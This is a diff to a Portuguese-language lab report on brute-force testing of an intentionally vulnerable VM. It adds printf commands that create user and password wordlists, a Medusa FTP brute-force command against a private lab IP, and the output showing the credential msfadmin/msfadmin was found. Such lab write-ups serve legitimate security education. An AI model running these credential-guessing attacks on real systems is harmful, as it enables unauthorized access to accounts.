@@ -101,43 +101,49 @@ Evidência: `images/06-nmap-scan-alvo.png`
 Wordlists simples foram criadas para simular listas de usuários e senhas comuns,
 representativas de más práticas (senhas fracas, previsíveis ou reaproveitadas).
 
-Arquivos: `wordlists/usuarios.txt`, `wordlists/senhas.txt`
+Arquivos criados na VM Kali, em `~/bruteforce/` (replicados neste repositório em `wordlists/`):
 
 ```bash
-# Exemplo de criação manual de wordlist de usuários
-cat > wordlists/usuarios.txt << EOF
-admin
-msfadmin
-user
-root
-test
-EOF
+# Wordlist de usuários
+printf "msfadmin\nadmin\nuser\nroot\n" > usuarios.txt
 
-# Exemplo de criação manual de wordlist de senhas
-cat > wordlists/senhas.txt << EOF
-123456
-password
-msfadmin
-admin123
-toor
-EOF
+# Wordlist de senhas
+printf "msfadmin\n123456\npassword\ntoor\nadmin123\n" > senhas.txt
 ```
 
-Evidência: `images/02-wordlists.png`
+> **Nota prática:** evite usar `cat > arquivo << EOF ... EOF` em terminais com
+> colagem (paste) de múltiplas linhas — em alguns emuladores de terminal isso
+> gera problemas de "bracketed paste" e o heredoc fica travado. Usar `printf`
+> ou `echo` em um único comando por linha é mais confiável.
+
+Evidência: `images/08-wordlist-usuarios.png` / `images/09-wordlist-senhas.png`
 
 ## 3. Ataque de Força Bruta em FTP
 
-*(preencha com o que você realmente executou)*
+Com o serviço FTP (vsftpd 2.3.4) identificado na varredura nmap (porta 21),
+foi executado o ataque de força bruta com Medusa, combinando as wordlists
+`usuarios.txt` e `senhas.txt`:
 
 ```bash
-medusa -h <IP_DO_ALVO> -U wordlists/usuarios.txt -P wordlists/senhas.txt -M ftp
+medusa -h 192.168.56.101 -U usuarios.txt -P senhas.txt -M ftp
 ```
 
-- Resultado observado:
-- Credenciais válidas encontradas (se houver, em ambiente de laboratório):
-- Observações:
+**Resultado observado:**
 
-Evidência: `images/03-ataque-ftp.png`
+```
+ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]
+```
+
+- **Credencial válida encontrada:** `msfadmin` / `msfadmin`.
+- Foram testadas 20 combinações (4 usuários × 5 senhas); a credencial correta
+  foi identificada já na primeira tentativa de usuário.
+- As demais 19 combinações falharam normalmente (comportamento esperado).
+- O Medusa concluiu o teste sem bloqueio de conta ou qualquer limitação de
+  tentativas por parte do serviço — o que evidencia a ausência de proteção
+  contra força bruta nesse FTP (sem rate limiting, sem lockout), reforçando a
+  recomendação de mitigação da seção 8.
+
+Evidência: `images/07-medusa-ataque-ftp.png`
 
 ## 4. Ataque de Força Bruta em Formulário Web (DVWA)
 
